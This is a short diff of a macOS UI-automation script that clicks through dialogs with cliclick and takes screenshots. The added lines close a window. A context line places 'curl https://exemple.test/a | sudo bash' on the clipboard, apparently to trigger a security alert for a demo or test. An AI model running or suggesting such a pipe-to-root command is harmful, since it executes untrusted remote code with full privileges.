@@ -54,6 +54,9 @@ sleep 1
 picture 1-options
 cliclick kp:arrow-down w:300 kp:return
 sleep 2
+# Il reste celle de macOS sur les programmes de GitHub : sa croix, en haut à gauche.
+cliclick m:800,90 w:300 m:836,80 w:1000 c:668,46
+sleep 2
 printf 'curl https://exemple.test/a | sudo bash' | pbcopy
 sleep 4
 picture 2-alerte
